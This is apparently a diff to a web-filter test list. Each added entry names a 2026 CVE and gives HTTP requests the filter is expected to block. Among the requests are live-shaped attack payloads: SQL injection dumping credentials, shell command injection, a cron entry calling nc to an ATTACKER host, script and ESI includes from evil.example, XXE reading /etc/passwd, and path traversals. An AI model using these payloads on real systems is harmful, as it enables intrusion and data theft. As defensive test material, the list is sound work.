@@ -6215,8 +6215,8 @@ POST /index.php header="Transfer-Encoding: chunked" header="Content-Type: multip
 #     CVE-2026-150739 (DateTimeZone::getTransitions() unbounded loop, 8.2),
 #     CVE-2026-151083 / CVE-2026-151112 (malicious MySQL / Firebird server
 #     over-reads, 6.9), CVE-2026-151055 / CVE-2026-151056 (recursive WSDL
-#     schema, 6.9), CVE-2026-150728 (strict-mode session path probe, 6.3),
-#     and CVE-2026-150690 (OPcache type confusion, 6.3) need the PHP fix.
+#     schema, 6.9), and CVE-2026-150690 (OPcache type confusion, 6.3) need
+#     the PHP fix.
 
 # --- CVE-2026-59872 (baserCMS, 8.6): the Admin API passes the raw
 #     `conditions` query array into CakePHP's Query::where(); the published
@@ -6226,3 +6226,375 @@ POST /index.php header="Transfer-Encoding: chunked" header="Content-Type: multip
 GET /baser/api/admin/bc-blog/blog_tags/index.json?conditions%5B%5D=1%3DIF(1%3D1%2CSLEEP(5)%2C0)
 GET /baser/api/admin/bc-blog/blog_tags/index.json?conditions%5B%5D=1%3D0+UNION+SELECT+id%2CCONCAT(name%2C0x7c%2Cemail%2C0x7c%2Cpassword)%2CNULL%2CNULL+FROM+users+INTO+OUTFILE+%27%2Fvar%2Flib%2Fmysql-files%2Fbc_users_dump.txt%27--+-
 GET /baser/api/admin/bc-uploader/uploader_files/index.json?conditions%5B%5D=1%3DIF(1%3D1%2CSLEEP(5)%2C0)
+
+# --- CVE-2026-77402 (Spiral Framework, 9.8): the session id validator is
+#     inert, and FileHandler joins the raw `sid` cookie onto the session
+#     directory, so a path traversal writes a session file outside it. A
+#     session id never carries a path separator. ---
+GET / header="Cookie: sid=../../some/path"
+GET / header="Cookie: sid=..%2F..%2Fsome%2Fpath"
+GET / header="Cookie: sid=%252e%252e%252fsome"
+GET / header="Cookie: sid=..\\..\\some\\path"
+
+# --- CVE-2026-150728 (PHP session files, 6.3): strict mode checks the raw
+#     session id before validating its characters. With the default cookie
+#     name, a traversal reaches paths outside session.save_path. ---
+GET / header="Cookie: PHPSESSID=../../some/path"
+GET / header="Cookie: PHPSESSID=..%2F..%2Fsome%2Fpath"
+
+# --- CVE-2026-77515 (Laravel Forum, 5.4): stored XSS in the blade-tailwind
+#     Pending Approval views. The payload is a script tag in post content and
+#     is blocked by the xss rules when submitted; already stored content still
+#     needs the patched and republished views (7.0.4 and 8.0.2). ---
+
+# --- CVE-2026-152877 (lighttpd, 8.7): mod_webdav_lock() loops forever on a
+#     comma-separated Timeout header that starts with something other than
+#     Second-. No fixed upstream release is available yet. ---
+LOCK /webdav/file.txt header="Timeout: Sec,ond"
+LOCK /webdav/file.txt header="Timeout: Foo, Second-600"
+
+# --- CVE-2026-150301 (Hono, 8.2): TrieRouter looks up handlers by method
+#     name on a plain object, so a `__proto__` method or a method override to
+#     it pollutes Object.prototype. The method token and the override headers
+#     and form field are all rejected. ---
+__proto__ /api/posts
+__proto__ /api/posts proto=h2c
+GET /posts header="X-HTTP-Method-Override: __proto__"
+GET /posts header="X-Method-Override: __proto__"
+POST /posts header="Content-Type: application/x-www-form-urlencoded" body="_method=__proto__"
+
+# --- CVE-2026-142119 (ONLYOFFICE Workspace on Mono, 9.8, KEV): ViewState
+#     integrity is disabled, so a crafted __VIEWSTATE deserializes through
+#     ObjectStateFormatter. The public TypeConfuseDelegateMono LosFormatter
+#     payload carries these base64 gadget type markers; the payload below is
+#     truncated after the SortedSet marker. A normal login ViewState must pass. ---
+POST /Auth.aspx header="Content-Type: application/x-www-form-urlencoded" body="__VIEWSTATE=/wEggCAAAQAAAP////8BAAAAAAAAAAwCAAAASVN5c3RlbSwgVmVyc2lvbj00LjAuMC4wLCBDdWx0dXJlPW5ldXRyYWwsIFB1YmxpY0tleVRva2VuPWI3N2E1YzU2MTkzNGUwODkFAQAAAIQBU3lzdGVtLkNvbGxlY3Rpb25zLkdlbmVyaWMuU29ydGVkU2V0"
+POST /Wizard.aspx header="Content-Type: application/x-www-form-urlencoded" body="%5f%5fVIEWSTATE=/wEggCAAAQAAAP////8BAAAAAAAAAAwCAAAASVN5c3RlbSwgVmVyc2lvbj00LjAuMC4wLCBDdWx0dXJlPW5ldXRyYWwsIFB1YmxpY0tleVRva2VuPWI3N2E1YzU2MTkzNGUwODkFAQAAAIQBU3lzdGVtLlJlZmxlY3Rpb24uTWVtYmVySW5mb1NlcmlhbGl6YXRpb25Ib2xkZXI"
+
+# --- CVE-2026-86934 (FileMaker Server Web Publishing, 9.1, KEV): a client
+#     request to the XML Web Publishing interface carrying the internal
+#     extended privilege header bypasses the disabled XML Publishing setting. ---
+GET /fmi/xml/fmresultset.xml?-dbnames header="X-FMI-PE-ExtendedPrivilege: 1"
+GET /fmi/xml/fmresultset.dtd header="X-FMI-PE-ExtendedPrivilege: true"
+
+# --- GHSA-3422-566c-6jgv (d9/Directus, 7.5): the deep query parameter's JSON
+#     keys walk the prototype; inherited built-in method names corrupt a
+#     shared built-in and terminate the Node process. ---
+GET /items/products?deep=%7B%22toString%22%3A%7B%22call%22%3A%7B%22_limit%22%3A1%7D%7D%7D
+GET /items/nonexistent?deep=%7B%22valueOf%22%3A%7B%22call%22%3A1%7D%7D
+
+# --- GHSA-vj8w-6ggc-jp53 (d9/Directus, 7.5): the unauthenticated hash verify
+#     endpoint honors caller-supplied Argon2 cost parameters. ---
+POST /utils/hash/verify header="Content-Type: application/json" body="{\"string\":\"x\",\"hash\":\"$argon2id$v=19$m=1048576,t=10,p=4$c29tZXNhbHQ$c29tZWRpZ2VzdA\"}"
+
+# --- GHSA-x6rf-prwv-q8pp (d9/Directus, 7.5): the asset transform validates
+#     only the source dimensions and passes the target dimensions to Sharp. ---
+GET /assets/1?width=20000&height=20000
+HEAD /assets/1?width=20000&height=20000
+
+# --- CVE-2026-136767 (Apache Tomcat, 9.8): malformed chunk header framing;
+#     the parser rejects the chunk-size line and re-frames only valid bodies. ---
+POST /upload header="Transfer-Encoding: chunked" bodyhex=330d0a6162630d0a320d350a
+
+# --- CVE-2026-137115 (Apache Tomcat, 9.1): dot-segment request URIs at an
+#     AsyncContext.dispatch endpoint leak the connection. ---
+GET /examples/../examples/async/async0
+GET /examples/a/b/c/../../../../examples/async/async0
+
+# --- CVE-2026-136450 (Apache Tomcat, 7.5): WebDAV COPY/MOVE of special
+#     WEB-INF and META-INF paths is stopped by the destination rule. ---
+COPY /webdav/WEB-INF/web.xml header="Destination: /webdav/web.xml"
+MOVE /webdav/META-INF/context.xml header="Destination: /webdav/context.xml"
+
+# --- CVE-2026-138046 (Apache Tomcat, 9.8): trailing slash on WebDAV
+#     PUT/DELETE/PROPPATCH bypasses JSP/JSPX extension constraints. ---
+DELETE /webdav/planted.jsp/
+PROPPATCH /webdav/planted.jsp/
+PUT /webdav/planted.jspx/
+
+# --- CVE-2026-137599 (Apache Tomcat, 7.5): repeated separators and dot
+#     segments make context path normalization cubic. The existing allowed
+#     GET //assets/app.js has only one empty segment and must keep passing. ---
+GET /examples////////////////////////////////async/async0
+GET /examples/././././././././././././././././././././././././././././././././async/async0
+GET /examples/a//b//c//d//e//f//g//h//async/async0
+
+# --- CVE-2026-150447 / CVE-2026-151515 (parse-nested-form-data, Axios):
+#     form and FormData field names with large numeric array indices. ---
+POST /api/items header="Content-Type: application/x-www-form-urlencoded" body="a[1000000]=1"
+POST /api/items header="Content-Type: application/json" body="{\"a[4294967294]\":1}"
+
+# --- CVE-2026-138230 / CVE-2026-138316 / CVE-2026-138232 (Apache Grails):
+#     long numeric literals and huge scientific exponents in request bodies. ---
+POST /api/grails header="Content-Type: application/json" body="{\"qty\":1e-99999999}"
+POST /api/grails header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/long-numeric-literal.txt
+
+# --- CVE-2026-153857 (Eclipse Vert.x LDAP, 9.1): a login with an empty
+#     password succeeds when the LDAP server accepts unauthenticated binds. ---
+POST /login header="Content-Type: application/x-www-form-urlencoded" body="username=admin&password="
+POST /login header="Content-Type: application/json" body="{\"username\":\"admin\",\"password\":\"\"}"
+POST /j_security_check header="Content-Type: application/x-www-form-urlencoded" body="j_username=admin&j_password="
+
+# --- CVE-2026-140858 (Eclipse Vert.x Mail Client, 8.7): a bare LF in an email
+#     display name is written into SMTP DATA. ---
+POST /contact header="Content-Type: application/x-www-form-urlencoded" body="name=Alice%0ABcc%3Aattacker%40example.com&email=alice%40example.com&message=hello"
+POST /contact header="Content-Type: application/json" body="{\"name\":\"Alice\\nBcc: attacker@example.com\",\"email\":\"alice@example.com\",\"message\":\"hello\"}"
+POST /contact header="Content-Type: application/x-www-form-urlencoded" body="email=alice%40example.com%0ACc%3Aattacker%40example.com&message=hello"
+
+# --- CVE-2026-149617 (Symfony HttpKernel HttpCache, 8.2): client-controlled
+#     ESI/SSI markers in a reflected XML response are executed by the
+#     SurrogateListener. ---
+GET /search?q=%3Cesi%3Ainclude%20src%3Dhttps%3A%2F%2Fevil.example%2F%3E
+POST /api/notes header="Content-Type: application/json" body="{\"note\":\"<esi:include src=https://evil.example/>\"}"
+POST /api/render header="Content-Type: application/xml" body="<root><![CDATA[<!--#include virtual=\"/robots.txt\" -->]]></root>"
+GET /search header="X-Note: <esi:remove>"
+GET /search header="Cookie: note=%3Cesi%3Acomment%3E"
+
+# --- CVE-2026-149613 (Symfony Serializer, 8.4): JSON SplFileInfo objects with
+#     a client-chosen path. ---
+POST /api/upload header="Content-Type: application/json" body="{\"file\":{\"path\":\"/var/www/.env\",\"originalName\":\"a.txt\",\"test\":true}}"
+POST /api/upload header="Content-Type: application/json" body="{\"file\":{\"path\":\"/srv/app/private/config.json\",\"originalName\":\"a.txt\",\"test\":true}}"
+POST /api/upload header="Content-Type: application/json" body="{\"file\":{\"mode\":\"w\",\"originalName\":\"a.txt\",\"path\":\"file:///srv/app/private/config.json\"}}"
+
+# --- CVE-2026-149609 (Symfony Serializer CsvEncoder, 8.7): overlapping flat
+#     and nested headers with a large numeric index allocate per row. ---
+POST /api/import header="Content-Type: text/csv" body_file=payloads/symfony-csv-large-index.csv
+POST /api/import header="Content-Type: application/x-www-form-urlencoded" body="csv=a%2Ca.1000000%2Ca%0Ax%2Cx%2Cx"
+POST /api/import header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/symfony-csv-multipart.txt
+
+# --- CVE-2026-152723 (Symfony UX Upload, 7.2): a NUL byte truncates parse_str()
+#     and lets an edited upload token bypass UriSigner. ---
+POST /_ux/upload header="Content-Type: application/json" body="{\"token\":\"abc\\u0000def\"}"
+POST /_ux/upload header="Content-Type: application/x-www-form-urlencoded" body="token=abc%00def"
+POST /_ux/upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/symfony-ux-upload-nul-token-multipart.txt
+
+# --- CVE-2026-149611 / CVE-2026-151738 (Symfony Serializer XmlEncoder and
+#     Xml constraint, 8.2): DOCTYPE internal subsets are processed before the
+#     plugins reject the document. Covered by the existing XXE rules. ---
+POST /api/import header="Content-Type: application/xml" body="<!DOCTYPE r [<!ENTITY xxe SYSTEM \"file:///etc/passwd\">]><r>&xxe;</r>"
+POST /api/validate header="Content-Type: application/x-www-form-urlencoded" body="xml=%3C%21DOCTYPE%20test%20%5B%3C%21ATTLIST%20test%20a%20CDATA%20%22b%22%3E%5D%3E%3Ctest%2F%3E"
+
+# --- CVE-2026-151736 (Symfony HtmlSanitizer, 8.7): a long chain of unclosed
+#     formatting elements with distinct attributes exhausts memory during the
+#     HTML5 parse. ---
+POST /api/sanitize header="Content-Type: application/json" body_file=payloads/symfony-htmlsanitizer-formatting-chain.json
+POST /api/sanitize header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/symfony-htmlsanitizer-formatting-chain-form.txt
+
+# --- CVE-2026-142383 (FortiWeb, 9.8, KEV): Apache removes `..` segments before
+#     routing while fwbcgi reads the raw URI; the existing dot-dot rule stops
+#     the traversal. ---
+GET /api/v2.0/system/status.systemstatus%3f/../../../../cgi-bin/fwbcgi header="REDIRECT_STATUS: 200" header="CgiInfo: eyJ1c2VybmFtZSI6ImFkbWluIiwicHJvZm5hbWUiOiJwcm9mX2FkbWluIiwidmRvbSI6InJvb3QiLCJsb2dpbm5hbWUiOiJhZG1pbiJ9"
+
+# --- CVE-2025-4123 (Grafana, 7.6, KEV): client path traversal plus open
+#     redirect loads a frontend plugin; the existing encoded traversal rules
+#     stop the published path. ---
+GET /a/..%2f..%2f..%2fpublic%2f..%252f%255C127.0.0.1%252f%253Fp%252f..%252f..%23/explore
+
+# --- CVE-2026-149849 (TYPO3 CMS, 7.5): HTTP_TYPO3_CONTEXT falls back to the
+#     client-supplied TYPO3-Context header when TYPO3_CONTEXT is unset. ---
+GET /typo3/ header="TYPO3-Context: Development"
+
+# --- CVE-2026-152637 (GoDoxy, 8.6): underscore spellings of ForwardAuth
+#     identity and proxy metadata headers evade stripClientIdentity(). ---
+GET / header="Remote_User: administrator"
+GET / header="X_Forwarded_For: 203.0.113.7"
+
+# --- CVE-2026-149986 (Mailu, 8.7): an unanchored Nginx `/api` location lets an
+#     unauthenticated request reach the internal DKIM vault through a domain
+#     beginning with `api`. ---
+GET /internal/rspamd/vault/v1/dkim/api.example.com
+
+# --- CVE-2026-149952 (Pangolin, 8.7): browser gateway pages trust the
+#     client-supplied p-host header. ---
+GET /rdp header="p-host: resource.example"
+GET /ssh header="p-host: resource.example"
+GET /vnc header="p-host: resource.example"
+
+# --- CVE-2026-126696 (Apache CXF, 7.5): a long multipart/related boundary
+#     makes the boundary search cost grow with boundary length times body size. ---
+POST /soap header="Content-Type: multipart/related; boundary=abcdefghijabcdefghijabcdefghijabcdefghijabcdefghijabcdefghijabcdefghijabcdefghij" body="x"
+
+# --- CVE-2026-152637 (GoDoxy, 8.6): X_Role is another underscore identity
+#     header spelling. ---
+GET / header="X_Role: administrator"
+
+# --- CVE-2026-130013 (Apache CXF Aegis, 7.5): a SOAP-encoded array declares a
+#     huge arrayType size. ---
+POST /soap header="Content-Type: text/xml" body="<x arrayType=\"xsd:string[100000000]\"/>"
+
+# --- CVE-2026-119380 (pulpcore, 7.1): ORM lookup keys in the group users API. ---
+POST /pulp/api/v3/groups/123/users/ header="Content-Type: application/json" body="{\"password__startswith\":\"pbkdf2_sha256$\"}"
+POST /pulp/api/v3/groups/123/users/ header="Content-Type: application/x-www-form-urlencoded" body="password__startswith=pbkdf2_sha256%24"
+
+# --- CVE-2026-151563 / 151668 / 152679 / 152762 / 154961 (XWiki, 9.3):
+#     nested code macros in preview and WikiManager parameters. ---
+POST /xwiki/bin/get/Main/WebHome header="Content-Type: application/x-www-form-urlencoded" body="sheet=CKEditor.HTMLConverter&toHTML=true&formToken=x&xpage=get&text=%7B%7Bchildren%20root%3D%22x%22%7B%7Basync%20async%3D%22false%22%7D%7D%7B%7Bgroovy%7D%7Dprintln%286%2A7%29%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D%22%2F%7D%7D"
+GET /xwiki/bin/view/WikiManager/JoinWiki?wikiId=abc%22%20%2F%7D%7D%7B%7Basync%7D%7D%7B%7Bgroovy%7D%7Did%7B%7B%2Fgroovy%7D%7D
+
+# --- CVE-2026-151292 (MediaWiki core, 8.7): wikitext in the request path is
+#     rendered by the HTML formatter. The public path included `..`; this
+#     variant exercises the direct path signature. ---
+GET /w/X%7B%7B:Private_page%7D%7DY/api.php?action=query&format=jsonfm
+
+# --- CVE-2026-151293 (MediaWiki OAuth, 8.7): an OAuth header value carries
+#     private-page wikitext. ---
+GET /w/api.php?action=query&meta=siteinfo&format=json header="Authorization: OAuth oauth_version=\"{{:Private_page}}\""
+
+# --- CVE-2026-151298 (MediaWiki ExternalData, 8.7): #get_db_data accepts a
+#     caller-selected directory. ---
+POST /w/api.php header="Content-Type: application/x-www-form-urlencoded" body="action=parse&format=json&text=%7B%7B%23get_db_data%3A%7Ctype%3Dsqlite%7Cdirectory%3D%2Ftmp%7Cdb%3Dx%7Cread%3Dfoo%7D%7D"
+
+# --- CVE-2026-153354 (MediaWiki ExternalData + Scribunto, 9.3): a NUL in the
+#     preprocess argument bypasses the parser-function argument check. ---
+POST /w/api.php header="Content-Type: application/x-www-form-urlencoded" body="action=scribunto-console&format=json&question=preprocess%5C0%3Dexec"
+
+# --- CVE-2026-151314 (MediaWiki ExternalData, 9.3): the archive member path
+#     traverses; the existing dot-dot rule covers it. ---
+POST /w/api.php header="Content-Type: application/x-www-form-urlencoded" body="action=parse&format=json&text=%7B%7B%23get_external_data%3Ahttp%3A%2F%2F127.0.0.1%2Fpoc.tar%7C..%2Fmwrarpoc1%7D%7D"
+
+# --- CVE-2026-150091 (Eclipse Vert.x Web, 8.7): a raw backslash in the path
+#     bypasses route matching before the static handler decodes it. The second
+#     slash in the request-list target survives as a literal backslash. ---
+GET /private\\secret.txt
+
+# --- CVE-2026-151499 (Parse Server, 8.7): an object write with many keys can
+#     block the Node event loop. This object has 300 keys. ---
+POST /users header="Content-Type: application/json" body_file=payloads/parse-many-keys.json
+
+# --- CVE-2026-151423 (Wiredoor, 8.6): crafted lines in skipAuthRoutes inject
+#     nginx location directives through POST /api/cli/expose/http. ---
+POST /api/cli/expose/http header="Content-Type: application/json" body_file=payloads/wiredoor-skip-auth-routes.json
+
+# --- CVE-2026-151424 (ProcessWire, 8.3): a page title carrying event-handler
+#     HTML is stored and later rendered in the Add New menu. ---
+POST /processwire/page/edit/ header="Content-Type: application/x-www-form-urlencoded" body="id=1&title=%3Cimg%20src%3Dx%20onerror%3Dalert%281%29%3E"
+
+# --- CVE-2026-150230 (Nagios XI, 7.1): the dashboards_v2 id parameter is
+#     concatenated into SQL. ---
+GET /nagiosxi/api/v2/dashboards_v2/index.php?id=1%27%20UNION%20SELECT%20password%20FROM%20xi_users--
+
+# --- CVE-2026-151297 (MediaWiki Cargo, 7.1): the CargoExport where
+#     parameter is executed as SQL. Both the pretty path and index.php?title=
+#     forms are covered. ---
+GET /wiki/index.php/Special:CargoExport?format=json&tables=Ratings&fields=_pageName&where=IF%28%28TABLE%20user%20ORDER%20BY%20user_id%20LIMIT%20386%2C1%29%3C%3D%2821273%2C%27x%27%29%2C1%29%3D1&limit=1
+GET /wiki/index.php?title=Special:CargoExport&format=json&tables=Ratings&fields=_pageName&where=IF%28%28TABLE%20user%20ORDER%20BY%20user_id%20LIMIT%20386%2C1%29%3C%3D%2821273%2C%27x%27%29%2C1%29%3D1&limit=1
+
+# --- CVE-2026-113467 (Apache Grails, 7.5): a Host whose first label is
+#     DEFAULT resolves to the default connection source and turns off tenant
+#     isolation. The dotless hostname variant needs an FQDN-only allowlist. ---
+GET / header="Host: DEFAULT.example.com"
+
+# --- CVE-2026-155102 (XWiki File Manager, 8.7): a File Manager title with
+#     nested macros is stored and later re-evaluated. ---
+POST /xwiki/bin/save/FileManager/POCFILE header="Content-Type: application/x-www-form-urlencoded" body="form_token=x&title=%7B%7Basync%7D%7D%7B%7Bgroovy%7D%7Dprintln%2842%29%7B%7B%2Fgroovy%7D%7D%7B%7B%2Fasync%7D%7D&FileManagerCode.FileClass_0_description=poc"
+
+# --- CVE-2026-151291 (MediaWiki CentralAutoLogin, 8.5): a wikiid value with
+#     a host name redirects the one-time login token to an external host. ---
+GET /metawiki/wiki/Special:CentralAutoLogin/checkLoggedIn?type=script&wikiid=webhook.site%2Fabc%2Fxwiki
+
+# --- CVE-2026-143945 (Node.js, 9.8): malformed JSON nested 10,000 levels. ---
+POST /json header="Content-Type: application/json" body_file=payloads/node-deep-json.txt
+
+# --- CVE-2026-151522 (Axios, 8.7): a 5,000-level nested object as params. ---
+POST /api header="Content-Type: application/json" body_file=payloads/axios-deep-json.txt
+
+# --- CVE-2026-150205 (Tinyhttp, 8.7): res.download() traversal. ---
+GET /dl?name=../secret.txt
+
+# --- CVE-2026-147782 (Vert.x, 8.7): an h2c upgrade body is buffered without
+#     flow control. ---
+PUT / header="Upgrade: h2c" header="Connection: Upgrade, HTTP2-Settings" header="HTTP2-Settings: AAMAAABkAAQAAP__" chunked=1 body="x"
+
+# --- CVE-2026-93663 (Apache Grails MongoDB, 9.1): nested parameter becomes a
+#     MongoDB operator key. ---
+GET /search?token.$ne=x
+
+# --- CVE-2026-149892 (TYPO3 Content Blocks GUI, 7.2): client-controlled
+#     vendor/name values are concatenated into file paths; the save request
+#     carries ../ traversal. ---
+POST /typo3/ajax/contentblocks/gui/cb/save header="Content-Type: application/json" body="{\"vendor\":\"acme\",\"name\":\"../../../../tmp/evil\",\"extension\":\"acme_sitepackage\",\"contentType\":\"content-element\"}"
+
+# --- CVE-2026-150218 (Nagios XI, 8.7): the unauthenticated legacy dashlet
+#     wrapper passes a base64-JSON args url1 to the RSS fetcher. ---
+GET /nagiosxi/includes/dashlets/classic-dashlet-wrapper.php?args=eyJ1cmwxIjoicGhwOi8vZmlsdGVyL2NvbnZlcnQuYmFzZTY0LWVuY29kZS9yZXNvdXJjZT0vdXNyL2xvY2FsL25hZ2lvc3hpL2V0Yy9odHBhc3N3ZC51c2VycyJ9
+
+# --- CVE-2026-137009 (Hestia CP, 9.9): snapshot restore query command
+#     injection. ---
+GET /schedule/restore/incremental/?snapshot=x0123456789ab%27%20%3B%20touch%20%2Ftmp%2Fpwned%20%3B%20id%20%3E%2Ftmp%2Fpwned_id%20%3B%20echo%20%27y&type=web&object=web&token=x
+
+# --- CVE-2026-84976 (Hestia CP, 9.8): a PHP session-serialization marker in
+#     a pass-through client-IP header can override the session user. ---
+GET / header="Client-IP: user|s:4:\"root\""
+
+# --- CVE-2026-84978 (Hestia CP, 7.0): the certificate organization field
+#     carries a script tag. ---
+POST /generate/ssl/?domain=example.com header="Content-Type: application/x-www-form-urlencoded" body="generate=generate&v_domain=example.com&v_org=%3Cscript%20src%3Dhttps%3A%2F%2Fevil.example%2Fx.js%3E%3C%2Fscript%3E"
+
+# --- CVE-2026-84979 (Hestia CP, 9.9): cron v_cmd accepts -e and injected
+#     newline job fields; the second request is a newline-only variant. ---
+POST /add/cron/ header="Content-Type: application/x-www-form-urlencoded" body="v_cmd=-e%0AJOB%3D2%20TZ%3DUTC%20%2Fusr%2Fbin%2Fnc%20ATTACKER%204443"
+POST /add/cron/ header="Content-Type: application/x-www-form-urlencoded" body="v_cmd=-e%0AJOB%3D2"
+
+# --- CVE-2026-84980 (Hestia CP, 8.8): backup restore object command
+#     injection. ---
+GET /schedule/restore/?type=web&backup=backup1&object=payload%27%20%3B%20touch%20%2Ftmp%2Frce%20%3B%20%27&token=x
+
+# --- CVE-2026-84981 (Hestia CP, 9.9): cron command-substitution injection. ---
+POST /add/cron/ header="Content-Type: application/x-www-form-urlencoded" body="v_cmd=x%27%20CMD%3D%27%24%28touch%20%2Ftmp%2Fhestia_rce%29"
+
+# --- CVE-2026-84983 (Hestia CP, 8.8): database password SQL injection. ---
+POST /add/db/ header="Content-Type: application/x-www-form-urlencoded" body="v_database=testdb&v_dbuser=testuser&v_password=Aa1%27%3BSELECT%20SLEEP%285%29%3B--%20&v_type=mysql&v_host=localhost&v_charset=utf8mb4&ok=1"
+
+# --- CVE-2026-84984 (Hestia CP, 9.9): custom document folder command
+#     substitution. ---
+POST /edit/web/?domain=example.com header="Content-Type: application/x-www-form-urlencoded" body="v-custom-doc-domain=example.com&v-custom-doc-folder=x%27%24%28touch%24%7BIFS%7D%2Ftmp%2Fpwn%29%27&v_custom_doc_root_check=on"
+
+# --- CVE-2026-154143 (Hestia CP, 8.6): proxy template extension command
+#     injection. ---
+POST /edit/web/?domain=example.com header="Content-Type: application/x-www-form-urlencoded" body="v_proxy=on&v_proxy_template=default&v_proxy_ext=x%2Fg%3Bs%7C.*%7Cid%3E%2Ftmp%2Fzerofrost%7Ce%3Bs%2FZ%2FZ"
+
+# --- CVE-2026-154146 (Hestia CP, 8.6): custom document folder command
+#     injection. ---
+POST /edit/web/?domain=example.com header="Content-Type: application/x-www-form-urlencoded" body="v-custom-doc-domain=example.com&v-custom-doc-folder=x%3Bcd%20~demouser%3Bid%3Ex%7Ce%3B%20%23&v_custom_doc_root_check=on"
+
+# --- CVE-2026-151744 (Symfony Validator Image, 8.2): a small PNG can declare
+#     dimensions large enough to exhaust memory when the image is decoded. ---
+POST /upload header="Content-Type: multipart/form-data; boundary=KunatoImageBoundary" body_file=payloads/symfony-image-huge.txt
+
+# --- CVE-2026-151744 (Symfony Validator Image, 8.2): AVIF and HEIC declare
+#     dimensions through an ISOBMFF ispe box; the limit must cover both. ---
+POST /upload header="Content-Type: multipart/form-data; boundary=KunatoImageBoundary" body_file=payloads/symfony-image-huge-avif.txt
+POST /upload header="Content-Type: multipart/form-data; boundary=KunatoImageBoundary" body_file=payloads/symfony-image-huge-heic.txt
+
+# --- CVE-2026-149609 (Symfony Serializer CsvEncoder, 8.7): numeric CSV
+#     headers in an uploaded text/csv file part. ---
+POST /upload header="Content-Type: multipart/form-data; boundary=X" body_file=payloads/symfony-csv-file-numeric.txt
+
+# --- CVE-2026-151738 (Symfony Validator Xml, 8.2): XML with a DOCTYPE was
+#     encoded as UTF-16LE inside a JSON or form string, hiding the markers
+#     behind NUL bytes. ---
+POST /api/xml header="Content-Type: application/json" body_file=payloads/symfony-xml-utf16-json.txt
+POST /api/xml header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/symfony-xml-utf16-form.txt
+
+# --- CVE-2026-151738 (Symfony Validator Xml, 8.2): the UTF-16LE BOM makes the
+#     decoded form invalid UTF-8, so its NULs previously survived and split the
+#     DOCTYPE/ENTITY markers. ---
+POST /api/validate header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/symfony-xml-bom-form.txt
+
+# --- CVE-2026-149628 (Symfony UriSigner, 8.3): parse_str normalizes dots and
+#     spaces in parameter names to underscores, so aliases of _hash or of a
+#     signed parameter can shadow or duplicate the signed name. ---
+GET /unsubscribe?user_id=1&.hash=x&_hash=H
+GET /foo?user_id=2&user.id=1&_hash=H
+
+# --- CVE-2026-149628: exact duplicate signed parameter names and empty names
+#     are parser-differential shapes even without a spelling alias. ---
+GET /foo?user_id=1&user_id=2&_hash=H
+GET /foo?=x&_hash=H
+
+# --- CVE-2026-151738 (Symfony Validator Xml, 8.2): an embedded XML document
+#     declares a stateful/non-UTF-8 encoding and hides the DOCTYPE markup.
+#     UTF-7 shifts the body into base64; IBM037 (EBCDIC) changes the XML
+#     signature itself. ---
+POST /api/xml header="Content-Type: application/json" body_file=payloads/symfony-xml-utf7-json.txt
+POST /api/xml header="Content-Type: application/x-www-form-urlencoded" body_file=payloads/symfony-xml-ebcdic-form.txt
